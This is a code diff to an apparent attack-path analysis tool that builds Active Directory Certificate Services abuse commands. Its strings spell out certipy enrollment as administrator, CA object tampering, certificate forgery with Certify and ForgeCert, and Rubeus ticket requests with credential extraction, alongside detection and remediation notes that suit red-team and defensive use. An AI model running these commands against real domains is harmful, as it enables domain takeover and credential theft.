@@ -389,7 +389,7 @@ function templateLinux(ctx, full) {
   const dn = dnOf(ctx);
   const set = (attr, v) => `${login(ctx)} set object '${dn}' ${attr} -v ${v}\n`;
   const enroll = `# Step 2: Enroll as Administrator\n` +
-    `certipy req ${me} -ca <ca_name> -template '${tpl}' -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
+    `certipy req ${me} -ca '<ca_name>' -template '${tpl}' -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
     `# Step 3: Log in with the certificate\n` +
     `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>\n`;
   if (full) {
@@ -456,7 +456,7 @@ function pkiLinux(ctx, type) {
   const dn = dnOf(ctx);
   const attr = type === "EnterpriseCA" ? "certificateTemplates" : type === "IssuancePolicy" ? "msDS-OIDToGroupLink" : "cACertificate";
   const read = `# Note the value there now: the next step replaces all of it\n` +
-    `${login(ctx)} get object '${dn}' --attr ${attr}\n`;
+    `${login(ctx)} get object '${dn}' --attr ${attr}${attr === "cACertificate" ? " --raw" : ""}\n`;
   if (type === "EnterpriseCA") {
     return read + `# Publish a template you can abuse (repeat -v for every template already there)\n` +
       `${login(ctx)} set object '${dn}' certificateTemplates -v '<template_there_now>' -v '<template>'\n` +
@@ -601,7 +601,7 @@ function ownerLinux(ctx) {
 
 function enrollLinux({ srcSam, tgtName, dom }) {
   return `# Request a certificate using the enrollment right\n` +
-    `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${stripDomain(tgtName)}'`;
+    `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '<ca_name>' -template '${stripDomain(tgtName)}'`;
 }
 function enrollWindows({ tgtName }) {
   return `# Request a certificate via Certify 2.0\n` +
@@ -1346,7 +1346,7 @@ export const EDGE_INTEL = {
     linuxAbuse: ({ srcName, tgtName, dom }) => {
       const tpl = stripDomain(srcName);
       return `# Step 1: Request certificate (check template MinKeySize if 4096 is required)\n` +
-        `certipy req -u '<user>@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${tpl}'\n` +
+        `certipy req -u '<user>@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '<ca_name>' -template '${tpl}'\n` +
         `# Step 2: Obtain TGT carrying ${stripDomain(tgtName)} privileges\n` +
         `certipy auth -pfx <user>.pfx -dc-ip <dc_ip>`;
     },
@@ -1578,9 +1578,10 @@ export const EDGE_INTEL = {
       `Certify.exe manage-self --dump-certs\n` +
       `# Forge an Administrator certificate with that PFX\n` +
       `Certify.exe forge --ca-cert <ca_pfx> --upn administrator --sid <administrator_sid>\n` +
-      `# Or with ForgeCert\n` +
-      `ForgeCert.exe --CaCertPath ca.pfx --CaCertPassword <pw> --Subject CN=User --SubjectAltName administrator@${dom} --NewCertPath admin.pfx --NewCertPassword <pw>\n` +
-      pfxLoginWindows("administrator", dom),
+      pfxLoginWindows("administrator", dom) + `\n` +
+      `# Or with ForgeCert, and log in with the password it puts on the PFX\n` +
+      `ForgeCert.exe --CaCertPath ca.pfx --CaCertPassword <pw> --Subject CN=User --SubjectAltName administrator@${dom} --NewCertPath admin.pfx --NewCertPassword <pfx_password>\n` +
+      `Rubeus.exe asktgt /user:administrator /domain:${dom} /certificate:admin.pfx /password:<pfx_password> /getcredentials /show /ptt`,
     opsec: "No CA issuance event is logged for a forged certificate; watch for CA key backup and PKINIT logons with certificates the CA never issued.",
     remediation: "Treat CA servers as Tier-0: only Tier-0 admins may log on, and protect the CA key with an HSM.",
     references: ["SpecterOps Certified Pre-Owned: DPERSIST1", "BloodHound edge: GoldenCert"]
